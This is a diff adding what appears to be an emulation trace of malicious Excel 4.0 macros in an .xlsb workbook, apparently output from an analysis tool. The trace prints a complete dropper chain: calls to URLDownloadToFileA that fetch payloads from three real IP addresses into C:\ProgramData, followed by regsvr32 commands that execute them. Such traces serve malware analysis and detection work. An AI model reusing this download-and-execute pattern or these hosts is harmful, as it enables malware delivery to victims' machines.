@@ -1,0 +1,33 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Tiposa!G1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Tiposa!G1
+XLM:G25                                          , FullEvaluation    , GOTO(Vtreytr!F17)
+XLM:F22                                          , HostAction        , REGISTER(D21,Hertip&"FileA",Tiposa!D20,D23,,Tiposa!D22,Tiposa!D23)
+XLM:F25                                          , FullEvaluation    , GOTO(Tiposa!G34)
+XLM:G38                                          , FullEvaluation    , GOTO(Tiposa1!G8)
+XLM:G11                                          , FullEvaluation    , 45000
+XLM:G19                                          , FullEvaluation    , GOTO(Tiposa3!H8)
+XLM:H15                                          , FullEvaluation    , GOTO(Detr!K18)
+XLM:K26                                          , FullEvaluation    , GOTO(Xwtrd!G18)
+XLM:G21                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://94.140.114.240/45000.dat","C:\ProgramData\Hroser1.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://94.140.114.240/45000.dat","C:\ProgramData\Hroser1.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:G22                                          , FullEvaluation    , GOTO(Xwtrdferyy!D11)
+XLM:D14                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://194.156.98.30/45000.dat","C:\ProgramData\Hroser2.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://194.156.98.30/45000.dat","C:\ProgramData\Hroser2.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:D17                                          , FullEvaluation    , GOTO(Xwtrd2!F14)
+XLM:F17                                          , HostAction        , CALL("uRlMon","URLDownloadToFileA","JJCCBB",0,"http://144.217.50.246/45000.dat","C:\ProgramData\Hroser3.ocx",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://144.217.50.246/45000.dat","C:\ProgramData\Hroser3.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:F20                                          , FullEvaluation    , GOTO(Xwtrd!G24)
+XLM:G26                                          , FullEvaluation    , GOTO(Tiposa2!H13)
+XLM:H15                                          , FullEvaluation    , GOTO(Tiposa6!H10)
+XLM:H20                                          , FullEvaluation    , GOTO(Tiposa2!H20)
+XLM:H22                                          , FullEvaluation    , GOTO(Tiposa1!G21)
+XLM:G22                                          , HostAction        , EXEC("regsvr32  C:\ProgramData\Hroser1.ocx")
+XLM:G23                                          , FullEvaluation    , GOTO(Tiposa1111!F20)
+XLM:F22                                          , HostAction        , EXEC("regsvr32 C:\ProgramData\Hroser2.ocx")
+XLM:F24                                          , FullEvaluation    , GOTO(Tiposa11111!E10)
+XLM:E12                                          , HostAction        , EXEC("regsvr32 C:\ProgramData\Hroser3.ocx")
+XLM:E14                                          , FullEvaluation    , GOTO(Tiposa1!G25)
+XLM:G26                                          , FullEvaluation    , GOTO(Tiposa2!H24)
+XLM:H29                                          , FullEvaluation    , GOTO(Tiposa1!G29)
+XLM:G30                                          , FullEvaluation    , RETURN()
